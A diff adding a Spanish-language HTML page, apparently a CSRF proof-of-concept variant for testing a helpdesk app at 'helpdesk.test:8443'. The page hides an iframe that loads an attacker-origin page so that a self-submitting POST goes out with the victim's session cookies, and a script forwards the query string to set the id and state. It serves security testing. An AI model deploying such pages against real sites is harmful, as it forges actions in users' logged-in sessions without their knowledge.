@@ -1,0 +1,27 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF V2 - Formulario dentro de iframe</title>
+</head>
+<body>
+<h1>V2: Formulario POST autoenviado dentro de un iframe</h1>
+<p>
+  Variante de V1: el formulario que hace el POST vive dentro de un
+  <code>&lt;iframe&gt;</code> que carga una página auxiliar propia del mismo
+  origen atacante (<code>v2_inner.html</code>). El iframe se oculta con
+  <code>style="display:none"</code> para que la víctima no note nada. El POST
+  sale igualmente con las cookies de sesión del dominio
+  <code>helpdesk.test:8443</code>, porque el envío del formulario lo decide
+  el documento cargado en el iframe, no el documento contenedor.
+</p>
+<p>Query recibida se reenvía al iframe para parametrizar id/estado.</p>
+<iframe id="marco" style="width:1px;height:1px;border:0" title="marco oculto"></iframe>
+<script>
+  (function () {
+    var qs = window.location.search;
+    document.getElementById("marco").src = "v2_inner.html" + qs;
+  })();
+</script>
+</body>
+</html>
